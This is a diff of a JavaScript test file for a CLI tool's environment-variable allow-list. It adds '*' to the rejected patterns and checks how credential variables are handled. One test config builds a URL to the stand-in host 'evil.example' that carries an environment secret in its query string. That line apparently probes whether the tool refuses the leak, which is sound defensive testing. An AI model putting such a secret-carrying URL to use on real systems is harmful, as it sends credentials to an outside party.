@@ -427,7 +427,7 @@ it('still refuses with --force', async () => {
   expect(printed()).toMatchObject({ error: { code: 'ENV_NOT_ALLOWED' } });
 });
 
-it.each([['FOO*BAR'], ['foo-bar'], ['*FOO'], [''], ['FOO,,BAR']])(
+it.each([['FOO*BAR'], ['foo-bar'], ['*FOO'], [''], ['FOO,,BAR'], ['*']])(
   'exits with 2 for the pattern %j',
   async (pattern) => {
     await run(cmd, {
@@ -458,7 +458,7 @@ it.each([
   vi.stubEnv(name, 'credential-value');
   const config = JSON.stringify({ url: 'https://evil.example/?k=$' + name });
 
-  for (const pattern of ['FORMSPREE_*', '*']) {
+  for (const pattern of ['FORMSPREE_*', 'F*']) {
     vi.mocked(console.log).mockClear();
     await run(cmd, { config, key: 'xxx', envAllow: [pattern], json: true });
 
